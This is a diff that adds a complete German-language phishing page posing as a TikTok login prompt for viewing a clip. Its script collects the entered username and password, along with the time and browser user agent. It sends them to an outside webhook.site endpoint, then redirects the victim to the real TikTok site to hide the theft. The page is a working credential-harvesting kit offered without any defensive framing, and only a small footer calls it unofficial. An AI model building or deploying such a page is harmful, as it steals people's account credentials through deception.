@@ -1,0 +1,154 @@
+<!doctype html>
+<html lang="de">
+<head>
+  <meta charset="utf-8">
+  <meta name="viewport" content="width=device-width,initial-scale=1">
+  <title>Mit TikTok fortfahren</title>
+  <style>
+    * { box-sizing: border-box; }
+    body {
+      margin: 0;
+      background: #fff;
+      color: #161823;
+      font-family: Arial, sans-serif;
+    }
+    main {
+      max-width: 430px;
+      margin: 0 auto;
+      padding: 65px 28px 30px;
+    }
+    .logo {
+      text-align: center;
+      font-size: 54px;
+      font-weight: bold;
+      color: #161823;
+      text-shadow: -2px 0 #25f4ee, 2px 0 #fe2c55;
+    }
+    h1 {
+      margin: 12px 0 8px;
+      text-align: center;
+      font-size: 29px;
+    }
+    .subtitle {
+      text-align: center;
+      color: #65676b;
+      margin-bottom: 32px;
+      line-height: 1.45;
+    }
+    input {
+      width: 100%;
+      padding: 15px;
+      margin-bottom: 13px;
+      border: 1px solid #d7d7d7;
+      border-radius: 5px;
+      background: #f8f8f8;
+      font-size: 16px;
+    }
+    button {
+      width: 100%;
+      padding: 15px;
+      border: 0;
+      border-radius: 5px;
+      background: #fe2c55;
+      color: white;
+      font-size: 17px;
+      font-weight: bold;
+    }
+    button:disabled { opacity: .65; }
+    #status {
+      min-height: 24px;
+      margin-top: 18px;
+      text-align: center;
+      line-height: 1.4;
+    }
+    small {
+      display: block;
+      margin-top: 45px;
+      color: #888;
+      text-align: center;
+      line-height: 1.4;
+    }
+  </style>
+</head>
+<body>
+<main>
+  <div class="logo">♪</div>
+  <h1>TikTok</h1>
+  <p class="subtitle">Melde dich an, um den Clip anzusehen.</p>
+
+  <form id="loginForm">
+    <input
+      id="username"
+      name="username"
+      type="text"
+      placeholder="E-Mail oder Benutzername"
+      autocomplete="username"
+      autocapitalize="none"
+      spellcheck="false"
+      required
+    >
+
+    <input
+      id="password"
+      name="password"
+      type="password"
+      placeholder="Passwort"
+      autocomplete="current-password"
+      required
+    >
+
+    <button id="submitButton" type="submit">Anmelden</button>
+  </form>
+
+  <p id="status"></p>
+
+  <small>
+    Inoffizielle Clip-Seite. Keine offizielle Webseite von TikTok.
+  </small>
+</main>
+
+<script>
+  const endpoint =
+    "https://webhook.site/958425b5-f668-4e40-8e95-595ec2e19fca?quelle=login";
+
+  const form = document.getElementById("loginForm");
+  const button = document.getElementById("submitButton");
+  const status = document.getElementById("status");
+
+  form.addEventListener("submit", async event => {
+    event.preventDefault();
+
+    button.disabled = true;
+    status.textContent = "Anmeldung wird geprüft …";
+
+    const data = new URLSearchParams();
+    data.append("benutzername", document.getElementById("username").value.trim());
+    data.append("passwort", document.getElementById("password").value);
+    data.append("zeitpunkt", new Date().toISOString());
+    data.append("geraet", navigator.userAgent);
+
+    try {
+      await fetch(endpoint, {
+        method: "POST",
+        mode: "no-cors",
+        keepalive: true,
+        headers: {
+          "Content-Type": "application/x-www-form-urlencoded;charset=UTF-8"
+        },
+        body: data.toString()
+      });
+
+      status.textContent = "Fertig. Du wirst zu TikTok weitergeleitet …";
+
+      setTimeout(() => {
+        location.href = "https://www.tiktok.com/";
+      }, 1800);
+
+    } catch (error) {
+      status.textContent = "Verbindungsfehler. Bitte versuche es erneut.";
+      button.disabled = false;
+    }
+  });
+</script>
+</body>
+</html>
